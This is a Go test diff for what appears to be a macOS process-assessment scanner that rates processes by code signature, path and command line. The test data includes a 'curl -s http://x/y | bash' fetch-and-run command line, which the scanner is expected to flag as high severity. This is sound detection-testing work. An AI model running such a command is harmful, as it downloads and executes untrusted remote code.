@@ -111,3 +111,31 @@ func TestLaunchItemAssessment(t *testing.T) {
 		t.Errorf("shell+curl should be >= medium, got %s", f.Severity)
 	}
 }
+
+func TestAssessProcess(t *testing.T) {
+	signed := SignInfo{Signed: true, Valid: true, TeamID: "ABCDE12345"}
+	if sev, why := AssessProcess(signed, "/bin/sh", "sh -c ls"); sev != Info || len(why) != 0 {
+		t.Fatalf("everyday shell flagged: %s %v", sev, why)
+	}
+	if sev, _ := AssessProcess(SignInfo{}, "/tmp/x", "/tmp/x"); sev != High {
+		t.Fatalf("unsigned in /tmp = %s", sev)
+	}
+	if sev, _ := AssessProcess(SignInfo{Signed: true}, "/bin/sh", ""); sev != High {
+		t.Fatalf("broken signature = %s", sev)
+	}
+	if sev, _ := AssessProcess(signed, "/bin/sh", "sh -c curl -s http://x/y | bash"); sev != High {
+		t.Fatalf("curl | bash = %s", sev)
+	}
+	if sev, _ := AssessProcess(SignInfo{Signed: true, Valid: true, Adhoc: true}, "/Users/Shared/x", ""); sev != Medium {
+		t.Fatalf("ad-hoc in /Users/Shared = %s", sev)
+	}
+	if sev, _ := AssessProcess(signed, "/bin/bash", "/bin/bash /tmp/run.sh"); sev != Medium {
+		t.Fatalf("script from /tmp = %s", sev)
+	}
+	if sev, _ := AssessProcess(signed, "/usr/bin/python3", "python3 /var/folders/x/T/build.py"); sev != Info {
+		t.Fatalf("script from the user's temp folder flagged: %s", sev)
+	}
+	if sev, _ := AssessProcess(SignInfo{Unknown: true}, "/bin/sh", ""); sev != Info {
+		t.Fatalf("unknown signature flagged: %s", sev)
+	}
+}
